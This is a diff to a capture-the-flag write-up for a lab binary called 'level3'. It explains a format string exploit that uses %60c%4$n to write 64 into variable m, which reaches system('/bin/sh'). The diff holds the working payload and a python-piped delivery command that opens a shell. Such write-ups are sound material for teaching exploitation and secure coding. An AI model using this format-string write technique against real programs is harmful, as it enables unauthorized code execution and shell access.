@@ -154,9 +154,9 @@ Inspection in GDB confirms:
 x/wx 0x804988c
 ```
 
-Outpur:
+Output:
 
-```bash
+```gdb
 0x804988c <m>: 0x00000000
 ```
 
@@ -188,10 +188,14 @@ The target value is:
 64
 ```
 
-Since the address itself contributes 4 bytes to the output, the remaining padding required is:
+Since the address itself (`\x8c\x98\x04\x08`) contributes 4 bytes to the output, the remaining padding required is `60 characters`.
+
+Therefore:
 
 ```text
-60 characters
+Desired Total = 64
+Already Printed = 4
+Remaining = 60
 ```
 
 This is achieved using:
@@ -199,6 +203,8 @@ This is achieved using:
 ```text
 %60c
 ```
+
+before `%n` executes.
 
 ---
 
@@ -208,7 +214,7 @@ The payload is constructed using:
 
 | Component | Purpose |
 |---|---|
-| `\x8c\x98\x04\x08` | Target memory address |
+| `\x8c\x98\x04\x08` | Target `m` memory address |
 | `%60c` | Pads output to reach 64 characters |
 | `%4$n` | Writes number of printed characters to 4th argument |
 
@@ -216,6 +222,18 @@ Final payload:
 
 ```text
 \x8c\x98\x04\x08%60c%4$n
+```
+
+Result:
+
+```bash
+*(int *)0x0804988c = 64;
+```
+
+or
+
+```C
+m = 64;
 ```
 
 ---
@@ -228,6 +246,22 @@ The payload is delivered to the program while keeping the input stream open usin
 (python -c 'print("\x8c\x98\x04\x08" + "%60c" + "%4$n")'; cat) | ./level3
 ```
 
+After execution, the variable m contains:
+
+```text
+0x00000040
+```
+
+which satisfies the program's condition.
+
+The execution flow continues into the success branch and reaches:
+
+```C
+system("/bin/sh");
+```
+
+resulting in an interactive shell.
+
 # Why the Exploit Works
 
 The exploit succeeds because:
@@ -236,6 +270,29 @@ The exploit succeeds because:
 - `%n` allows arbitrary memory writes
 - stack arguments can be controlled via input
 - no input sanitization is performed
+
+The %n specifier is particularly dangerous because it performs a memory write. By:
+
+1. Placing the address of m at the beginning of the payload,
+2. Determining the correct stack offset (4),
+3. Printing exactly 64 characters,
+4. Executing %4$n,
+
+the attacker forces:
+
+```C
+m = 64;
+```
+
+The subsequent comparison:
+
+```C
+if (m == 64)
+```
+evaluates to true, allowing execution to enter the privileged code path and spawn a shell.
+
+This challenge demonstrates how format string vulnerabilities can be used not only for information disclosure but also for arbitrary memory modification and control-flow manipulation.
+
 
 # Pass
 
